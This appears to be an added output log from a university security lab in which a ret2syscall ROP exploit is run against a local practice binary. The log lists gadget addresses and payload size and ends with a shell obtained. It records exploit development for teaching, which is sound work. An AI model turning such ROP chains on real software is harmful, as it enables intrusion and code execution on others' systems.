@@ -1,0 +1,12 @@
+[*] 目标 attachments/ret2syscall
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] Loaded 85 cached gadgets for '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2syscall'
+[*] gadget pop_eax    pop eax ; ret                0x80bb196
+[*] gadget pop_edx_ecx_ebx pop edx ; pop ecx ; pop ebx ; ret 0x806eb90
+[*] gadget int_0x80   int 0x80                     0x8049421
+[*] /bin/sh = 0x80be408
+[*] payload 140 字节，ROP 链 7 项
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2syscall'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2syscall': pid 501
+[*] Process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2syscall' stopped with exit code 0 (pid 501)
+[+] ret2syscall 利用成功，shell 中 id -un = venus，uid = 1000
